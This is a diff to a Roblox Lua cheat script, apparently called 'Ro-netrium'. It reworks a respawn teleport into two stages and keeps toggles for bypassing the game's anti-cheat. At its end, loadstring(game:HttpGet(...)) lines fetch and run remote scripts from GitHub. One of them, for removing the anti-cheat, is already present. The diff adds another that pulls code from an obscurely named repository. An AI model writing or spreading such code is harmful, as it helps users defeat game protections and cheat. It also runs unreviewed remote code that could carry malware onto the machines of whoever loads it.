@@ -365,27 +365,58 @@ LoopToggle(MainTab, "Bypass Anti-Cheat 2 (Legacy)", "shield", "BypassAC2",
         fireTouch(ensureBypassPart())
     end)
 
---// [V3.6] SAFE RESPAWN TELEPORT - instant CFrame teleport on death/reset
---// Updated: the old multi-waypoint tween route is gone. After death/reset the
---// character is teleported to ONE location only: CFrame.new(624, 1149, 750).
-local RESPAWN_CFRAME = CFrame.new(624, 1149, 750)
+--[[
+    SAFE RESPAWN TELEPORT (2-STAGE)
+    Integrated with Library.Flags.SafeRespawn toggle
+]]
+
+local STAGE_1 = CFrame.new(624, 1149, 750)
+local STAGE_2 = CFrame.new(604, 982, 750)
+local DELAY   = 3
+
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+
 local safeRespawnConn = nil
 local safeRespawnBusy = false
 
 local function playSafeRespawnRoute(char)
     if safeRespawnBusy then return end
+    -- Cek flag LIBRARY, bukan hardcode
+    if not (Library and Library.Flags and Library.Flags.SafeRespawn) then return end
+    
     safeRespawnBusy = true
     task.spawn(function()
         local hrp = char:WaitForChild("HumanoidRootPart", 10)
-        if hrp then
-            task.wait(0.35) -- let the character fully load first (safe check)
-            if Library.Flags.SafeRespawn and not Library._destroyed then
-                local hum = char:FindFirstChildOfClass("Humanoid")
-                if hum and hum.Health > 0 then
-                    hrp.CFrame = RESPAWN_CFRAME
+        if not hrp then safeRespawnBusy = false return end
+        
+        -- Tunggu karakter fully loaded
+        task.wait(0.35)
+        
+        -- Double-check flag (user mungkin matikan saat loading)
+        if not (Library and Library.Flags and Library.Flags.SafeRespawn) then
+            safeRespawnBusy = false
+            return
+        end
+        
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if hum and hum.Health > 0 then
+            -- STAGE 1
+            hrp.CFrame = STAGE_1
+            
+            -- DELAY 3 DETIK
+            task.wait(DELAY)
+            
+            -- Re-check: karakter masih hidup? flag masih on?
+            if hum.Health > 0 and Library and Library.Flags and Library.Flags.SafeRespawn then
+                hrp = char:FindFirstChild("HumanoidRootPart")
+                if hrp then
+                    -- STAGE 2
+                    hrp.CFrame = STAGE_2
                 end
             end
         end
+        
         safeRespawnBusy = false
     end)
 end
@@ -393,20 +424,37 @@ end
 local function connectSafeRespawn()
     if safeRespawnConn then return end
     safeRespawnConn = LocalPlayer.CharacterAdded:Connect(playSafeRespawnRoute)
+    
+    -- Kalau karakter sudah ada saat toggle dinyalakan, langsung jalankan
+    local char = LocalPlayer.Character
+    if char and char:FindFirstChild("HumanoidRootPart") then
+        task.spawn(function() playSafeRespawnRoute(char) end)
+    end
 end
 
 local function disconnectSafeRespawn()
-    if safeRespawnConn then safeRespawnConn:Disconnect() safeRespawnConn = nil end
+    if safeRespawnConn then
+        safeRespawnConn:Disconnect()
+        safeRespawnConn = nil
+    end
+    safeRespawnBusy = false -- reset guard supaya tidak stuck
 end
 
+-- ============================================================
+-- INTEGRASI DENGAN UI TOGGLE KAMU
+-- ============================================================
 MainTab:CreateToggle({
-    Name = "Safe Respawn Teleport", Icon = "map-pin", Flag = "SafeRespawn", Default = true,
-    Tooltip = "On respawn (after death/reset): instantly teleports you to (624, 1149, 750) only. Turn off if you prefer the normal spawn position.",
+    Name = "Safe Respawn Teleport",
+    Icon = "map-pin",
+    Flag = "SafeRespawn",
+    Default = true,
+    Tooltip = "On respawn: TP TO (624,1149,750) → 3s → (604,982,750)",
     Callback = function(v)
         if v then connectSafeRespawn() else disconnectSafeRespawn() end
     end,
 })
--- hook the default (ON) state even if the library does not fire callbacks for defaults
+
+-- Hook default state (library kadang tidak fire callback untuk default value)
 if Library.Flags == nil or Library.Flags.SafeRespawn == nil or Library.Flags.SafeRespawn == true then
     connectSafeRespawn()
 end
@@ -2167,7 +2215,7 @@ end
 
 MainTab:Activate()
 
-Library:Notify("Script loaded " .. acRemoved .. " AC decoys destroyed • Bypass MAX enabled!", 5, "Ro-netrium", "check-circle")
+Library:Notify("Script loaded " .. acRemoved .. " AC decoys destroyed", 5, "Ro-netrium", "check-circle")
 
 -- Instant Click Activeted
 for i,v in pairs(game:GetService("Workspace"):GetDescendants()) do
@@ -2183,3 +2231,4 @@ end)
 
 -- Bypass Anti-Cheat
 loadstring(game:HttpGet("https://raw.githubusercontent.com/c00lhaxOFFICAL/GrayScriptsAntiCheatRemoverV2LITE/refs/heads/main/GrayGrayGray"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/NXC9UVXK/fJoKiecq-LOCALRNET/refs/heads/main/6APa5xBs-51safe.lua"))()
